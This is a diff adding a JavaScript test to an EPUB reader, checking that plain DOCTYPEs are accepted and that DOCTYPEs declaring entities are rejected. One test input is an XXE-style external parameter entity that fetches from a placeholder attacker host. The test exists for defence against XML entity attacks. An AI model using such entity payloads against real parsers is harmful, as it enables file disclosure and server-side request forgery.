@@ -127,3 +127,29 @@ test('unchanged EPUB passage survives a nearby edit when range/position/unique q
  const neither=structuredClone(row);const quote=neither.target[0].selector.find(item=>item.type==='TextQuoteSelector');quote.prefix='changed prefix';quote.suffix='changed suffix';assert.ok(edited.resolve(neither).error);
  const removed=await changed(html=>html.replace('Vector label','Diagram caption').replace('<mo>−</mo><mi>b</mi>','<mo>+</mo><mi>c</mi>'));assert.ok(removed.resolve(row).error);
 });
+test('a doctype that only names its DTD does not stop a book opening, and one that declares anything still does', async () => {
+    const doctypes = {
+        ncx: '<!DOCTYPE ncx PUBLIC "-//NISO//DTD ncx 2005-1//EN" "http://www.daisy.org/z3986/2005/ncx-2005-1.dtd">',
+        package: '<!DOCTYPE package PUBLIC "+//ISBN 0-9673008-1-9//DTD OEB 1.2 Package//EN" "http://openebook.org/dtds/oeb-1.2/oebpkg12.dtd">',
+        system: "<!doctype ncx\n SYSTEM 'ncx-2005-1.dtd'\n>",
+        bare: '<!DOCTYPE ncx>'
+    };
+    async function open({ ncx = '', opf = '' }) {
+        const zip = new JSZip();
+        zip.file('META-INF/container.xml', '<container><rootfiles><rootfile full-path="book.opf"/></rootfiles></container>');
+        zip.file('book.opf', `<?xml version="1.0"?>\n${opf}<package><metadata><title>Old</title></metadata><manifest><item id="ncx" href="toc.ncx" media-type="application/x-dtbncx+xml"/><item id="a" href="a.xhtml" media-type="application/xhtml+xml"/></manifest><spine toc="ncx"><itemref idref="a"/></spine></package>`);
+        zip.file('toc.ncx', `<?xml version="1.0"?>\n${ncx}<ncx><navMap><navPoint><navLabel><text>Top</text></navLabel><content src="a.xhtml"/></navPoint></navMap></ncx>`);
+        zip.file('a.xhtml', '<html><body><p>Text.</p></body></html>');
+        return openPublication(await zip.generateAsync({ type: 'arraybuffer' }), document);
+    }
+    for (const parts of [{ ncx: doctypes.ncx }, { ncx: doctypes.system }, { ncx: doctypes.bare }, { opf: doctypes.package, ncx: doctypes.ncx }])
+        assert.deepEqual((await open(parts)).nav.map(entry => entry.title), ['Top']);
+    for (const ncx of [
+        '<!DOCTYPE ncx [<!ENTITY a "a">]>',
+        '<!DOCTYPE ncx []>',
+        '<!DOCTYPE ncx SYSTEM "ncx.dtd" [<!ENTITY % remote SYSTEM "https://evil.test/x">%remote;]>',
+        `${doctypes.ncx}<!ENTITY a "a">`,
+        `${doctypes.ncx}<!DOCTYPE ncx [<!ENTITY a "a">]>`
+    ])
+        await assert.rejects(open({ ncx }), /DTD\/entity declarations/);
+});
